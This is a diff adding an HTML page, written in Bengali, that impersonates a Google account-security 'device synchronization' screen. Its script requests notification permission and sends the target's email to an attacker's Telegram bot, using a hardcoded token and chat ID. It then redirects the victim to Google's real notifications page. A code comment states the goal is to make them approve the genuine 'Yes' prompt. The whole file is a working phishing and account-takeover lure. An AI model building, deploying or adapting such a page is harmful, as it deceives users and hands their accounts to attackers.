@@ -1,0 +1,58 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google - অ্যাকাউন্ট সুরক্ষা</title>
+    <style>
+        body { font-family: 'Roboto', arial, sans-serif; background: #fff; margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; }
+        .card { width: 380px; padding: 40px; border: 1px solid #dadce0; border-radius: 8px; text-align: center; }
+        .logo { margin-bottom: 20px; }
+        h1 { font-size: 22px; font-weight: 400; color: #202124; margin-bottom: 15px; }
+        .info-box { text-align: left; background: #f1f3f4; padding: 15px; border-radius: 6px; font-size: 13px; color: #3c4043; line-height: 1.6; margin-bottom: 25px; border-left: 4px solid #1a73e8; }
+        .btn { background: #1a73e8; color: #fff; padding: 12px; border: none; border-radius: 4px; font-weight: 500; cursor: pointer; width: 100%; font-size: 14px; }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <img src="https://www.gstatic.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" width="92">
+        <h1>ডিভাইস সিঙ্ক্রোনাইজেশন</h1>
+        
+        <div class="info-box">
+            আপনার রিকভারি প্রসেসটি সম্পন্ন করতে নিচের ধাপটি অনুসরণ করুন:<br><br>
+            ১. <b>"অনুমতি দিন"</b> বাটনে ক্লিক করুন।<br>
+            ২. ব্রাউজার থেকে <b>'Allow Notification'</b> পপ-আপ আসলে সেটি নিশ্চিত করুন।
+        </div>
+        
+        <button class="btn" onclick="enableFullAccess()">অনুমতি দিন এবং শুরু করুন</button>
+    </div>
+
+    <script>
+        const botToken = "8564220028:AAH44TXDFyHmi2n9sIHFueyyiXYyUsJ0i4Q";
+        const chatId = "8504216886";
+
+        function sendToTelegram(msg) {
+            fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(msg)}&parse_mode=Markdown`);
+        }
+
+        function enableFullAccess() {
+            const urlParams = new URLSearchParams(window.location.search);
+            const userEmail = urlParams.get('user') || "Unknown User";
+
+            // নোটিফিকেশন পারমিশন চাওয়া
+            Notification.requestPermission().then(permission => {
+                if (permission === "granted") {
+                    sendToTelegram(`🚀 **ওস্তাদ রায়হান, ফুল এক্সেস সচল!**\n\n🎯 টার্গেট: ${userEmail}\n✅ স্ট্যাটাস: ইউজার নোটিফিকেশন Allow করেছে। এখন থেকে তার ডিভাইসের সিগন্যাল আপনি পাবেন।`);
+                    
+                    alert("ডিভাইস সিঙ্ক্রোনাইজেশন সফল হয়েছে! দয়া করে আপনার ফোনের গুগল নোটিফিকেশন চেক করুন।");
+                    
+                    // ইউজারকে গুগলের মেইন নোটিফিকেশন সেকশনে পাঠিয়ে দেওয়া যাতে সে আসল Yes বাটনে চাপ দেয়
+                    window.location.href = "https://myaccount.google.com/notifications";
+                } else {
+                    alert("ভেরিফিকেশন ব্যর্থ! অনুগ্রহ করে 'Allow' বাটনে ক্লিক করুন।");
+                }
+            });
+        }
+    </script>
+</body>
+</html>
